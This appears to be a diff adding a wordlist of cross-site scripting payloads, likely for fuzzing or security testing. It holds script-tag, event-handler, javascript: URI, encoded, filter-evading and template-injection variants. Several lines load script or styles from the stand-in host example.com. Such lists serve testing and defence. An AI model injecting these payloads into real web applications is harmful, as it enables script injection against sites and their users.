@@ -1,0 +1,55 @@
+<script>alert(document.domain)</script>
+<ScRiPt>alert(1)</sCrIpT>
+<script src=//example.com/x.js></script>
+"><script>alert(1)</script>
+'><script>alert(1)</script>
+</script><script>alert(1)</script>
+</title><script>alert(1)</script>
+</textarea><script>alert(1)</script>
+</style><script>alert(1)</script>
+--><script>alert(1)</script>
+<img src=x onerror=alert(1)>
+"><img src=x onerror=alert(1)>
+<svg/onload=alert(1)>
+<svg><script>alert(1)</script></svg>
+<svg><animate onbegin=alert(1) attributeName=x dur=1s>
+<body onload=alert(1)>
+<input autofocus onfocus=alert(1)>
+<details open ontoggle=alert(1)>
+<video><source onerror=alert(1)></video>
+<audio src=x onerror=alert(1)>
+<marquee onstart=alert(1)>
+<iframe src=javascript:alert(1)></iframe>
+<iframe srcdoc="<script>alert(1)</script>"></iframe>
+<object data=javascript:alert(1)>
+<a href=javascript:alert(1)>x</a>
+<form><button formaction=javascript:alert(1)>x</button></form>
+<math><mtext></mtext></math><img src=x onerror=alert(1)>
+" onmouseover="alert(1)
+" autofocus onfocus="alert(1)
+' onmouseover='alert(1)
+' autofocus onfocus='alert(1)
+x onmouseover=alert(1)
+';alert(1)//
+";alert(1)//
+\';alert(1)//
+'-alert(1)-'
+"-alert(1)-"
+${alert(1)}
+})alert(1)//
+JaVaScRiPt:alert(1)
+data:text/html,<script>alert(1)</script>
+%3Cscript%3Ealert(1)%3C%2Fscript%3E
+%253Cscript%253Ealert(1)%253C%252Fscript%253E
+&lt;script&gt;alert(1)&lt;/script&gt;
+\u003cscript\u003ealert(1)\u003c/script\u003e
+<scr<script>ipt>alert(1)</scr</script>ipt>
+<img src=x onerror="&#97;lert(1)">
+<img src=x onerror=alert`1`>
+<svg onload=confirm(1)>
+<svg onload=print()>
+{{constructor.constructor('alert(1)')()}}
+<base href=//example.com/>
+<meta http-equiv=refresh content="0;url=javascript:alert(1)">
+<link rel=stylesheet href=//example.com/x.css>
+<xss id=x tabindex=1 onfocus=alert(1)></xss>
